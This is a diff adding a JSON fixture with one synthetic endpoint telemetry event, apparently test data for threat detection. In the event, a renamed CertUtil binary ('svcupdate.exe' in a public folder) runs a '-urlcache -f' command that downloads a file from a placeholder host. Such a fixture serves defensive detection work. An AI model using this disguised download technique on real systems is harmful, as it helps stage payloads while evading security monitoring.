@@ -1,0 +1,18 @@
+[
+ {
+  "Timestamp": "2026-01-12T11:30:00Z",
+  "DeviceId": "a1b2c3d4e5f60718293a4b5c6d7e8f9012345678",
+  "DeviceName": "WS-FIN-07",
+  "ActionType": "ProcessCreated",
+  "FileName": "svcupdate.exe",
+  "FolderPath": "C:\\Users\\Public\\svcupdate.exe",
+  "ProcessCommandLine": "svcupdate.exe -urlcache -f https://cdn-update.example.com/a.txt C:\\Users\\Public\\a.txt",
+  "AccountName": "jsmith",
+  "AccountDomain": "CONTOSO",
+  "ProcessVersionInfoOriginalFileName": "CertUtil.exe",
+  "ProcessVersionInfoCompanyName": "Microsoft Corporation",
+  "InitiatingProcessFileName": "cmd.exe",
+  "InitiatingProcessFolderPath": "C:\\Windows\\System32\\cmd.exe",
+  "ReportId": 197113180
+ }
+]
